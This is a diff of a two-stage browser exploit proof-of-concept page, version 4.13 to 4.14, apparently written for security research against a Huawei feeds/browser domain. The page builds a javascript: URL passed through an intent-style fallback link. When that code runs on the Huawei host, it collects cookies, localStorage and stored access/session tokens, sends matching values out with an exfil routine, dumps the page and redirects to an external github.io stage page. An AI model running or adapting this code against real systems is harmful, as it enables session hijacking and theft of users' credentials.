@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.13 单页两阶段</div>
+<div id="ver">POC v4.14 两阶段回归版</div>
 <div id="st">初始化…</div>
 <p style="font-size:12px;color:#999">（阶段1自动触发；窗不足时降级手动单击）</p>
 <a id="go" href="#" style="font-size:22px">降级用：手动单击我</a>
@@ -36,23 +36,12 @@ var STAGE = /stage=2/.test(location.search) ? 2 : 1;
 var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741038946&to_app=hwbrowser&dy_scenario=topicinside&tn=1faa43ce70742fa8bdcc8f61f48501caa474cfdbbd8a21b5ba52784f96a20d3f&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link';
 var ZERO = 'https://ideet.github.io/huhu/deeptest/zero.html';
 
-/* 阶段1胜出分支：快速采集+转场（此轮victim加载已warm好tab插件集） */
-function WIN1_PAYLOAD() {
-  if (window.__P3_DONE) { return; }
-  window.__P3_DONE = 1;
-  try { document.title = 'P3-STAGE1@' + location.host; } catch (e) { }
-  try {
-    var R = { proof: 'P3@' + 'v4.13-s1' + ' ' + location.href, cookie: document.cookie.substring(0, 400) };
-    try { localStorage.setItem('p3r', JSON.stringify(R)); } catch (e) { }
-  } catch (e) { }
-  setTimeout(function () { location.href = ZERO + '?stage=2'; }, 300);
-}
-
-/* 阶段2胜出分支：完整采集（含pinia store的AT/ST）+整页dump */
+/* 胜出分支：完整采集（含pinia store的AT/ST）+整页dump+转场
+ * （v4.12已知必胜payload + 末尾转场到阶段2） */
 function WIN2_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.13-s2' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.14' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -89,7 +78,7 @@ function WIN2_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.13] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.14] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -181,8 +170,9 @@ function WIN2_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.13-STAGE2] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.14-STAGE1] ' + location.href + '（2.5秒后自动进入阶段2）</div>' + safe + '</body></html>');
       document.close();
+      setTimeout(function () { location.href = ZERO + '?stage=2'; }, 2500);
     } catch (e) { }
   }
   setTimeout(writeDump, 6000);
@@ -206,9 +196,8 @@ var go = document.getElementById('go');
 
 function rebuildHref() {
   try {
-    var win = STAGE === 2 ? WIN2_PAYLOAD : WIN1_PAYLOAD;
     var js = "javascript:try{if(location.host.indexOf('huawei.com')>-1){(" +
-      win.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
+      WIN2_PAYLOAD.toString() + ")()}else{(" + RETRY_PAYLOAD.toString() + ")()}}catch(e){}";
     go.href = 'zzqx9k://gift#want;S.browser_fallback_url=' + encodeURIComponent(js) +
       ';S.market_referrer=zzqx9k://warm;end';
   } catch (e) { }
@@ -230,8 +219,6 @@ if (STAGE === 2) {
   document.getElementById('st').textContent =
     'STAGE1 auto-fire@' + fire + 'ms ' + new Date().toLocaleTimeString() +
     (fire > 2700 ? '（窗不足：请关闭本tab新开tab重试）' : '（窗内，勿点击页面）');
-  /* 立即开火：插件warm由victim页加载本身完成（与开火时刻无关），
-   * 早开火=更多重试余量+更早straddle窗口 */
   go.click();
 }
 </script>
